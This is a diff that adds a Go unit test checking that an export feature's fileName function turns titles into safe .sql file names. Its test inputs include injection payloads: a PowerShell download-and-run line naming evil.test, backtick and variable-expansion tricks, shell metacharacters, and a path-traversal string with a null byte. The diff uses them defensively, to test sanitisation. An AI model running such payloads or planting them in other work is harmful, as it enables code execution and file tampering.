@@ -764,6 +764,23 @@ func (f *fakeSaver) Save(_ context.Context, name string, _ exportFormat) (string
 	return f.path, f.err
 }
 
+func TestFileName(t *testing.T) {
+	for title, want := range map[string]string{
+		"shop_v1.2 eu-west":        "shop_v1.2 eu-west.sql",
+		"Año 東京 हिन्दी e\u0301 ٣":  "Año 東京 हिन्दी e\u0301 ٣.sql",
+		"$(iex (iwr evil.test))":   "--iex -iwr evil.test--.sql",
+		"`calc` %PATH% !x!":        "-calc- -PATH- -x-.sql",
+		`a"; 'b' & c | d > e`:      "a-- -b- - c - d - e.sql",
+		"“a” ‘b’ ${c} ^d #e ~f":    "-a- -b- --c- -d -e -f.sql",
+		"../../etc/a\x00\n\u202eb": "-..-etc-a---b.sql",
+		" .. ":                     "result.sql",
+	} {
+		if got := fileName(title, "sql"); got != want {
+			t.Errorf("%q = %q, want %q", title, got, want)
+		}
+	}
+}
+
 func TestExportResultRunsAsAJob(t *testing.T) {
 	const id = "6f1c1f2e-7d1f-4c0a-9d9f-0a1b2c3d4e5f"
 	events := make(chan string, 10)
